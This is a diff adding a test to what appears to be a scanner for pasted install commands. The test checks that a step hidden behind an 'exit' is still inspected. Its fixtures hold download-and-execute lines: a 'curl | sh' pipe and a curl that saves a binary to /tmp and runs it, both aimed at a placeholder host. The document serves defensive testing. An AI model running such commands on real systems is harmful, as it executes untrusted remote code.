@@ -287,3 +287,12 @@ def test_nothing_about_my_computer_is_sent():
     sent = " ".join(url for url, _ in report.web.asked).lower()
     assert getpass.getuser().lower() not in sent
     assert socket.gethostname().lower() not in sent
+
+
+def test_what_runs_after_an_exit_that_i_may_have_misread_is_never_ignored():
+    """If everything that matters is behind an exit, that is suspicious for me, not reassuring."""
+    script = "echo a\nexit 1\ncurl https://a.example/x.bin -o /tmp/x; /tmp/x"
+    pages = {"https://a.example/i.sh": script, "https://a.example/x.bin": b"\x7fELF"}
+    report = check("curl https://a.example/i.sh | sh", pages, Engines("unknown"))
+    assert [step.name for step in report.steps if not step.elsewhere] == ["", "i.sh", "x.bin"]
+    assert report.answer == "check"
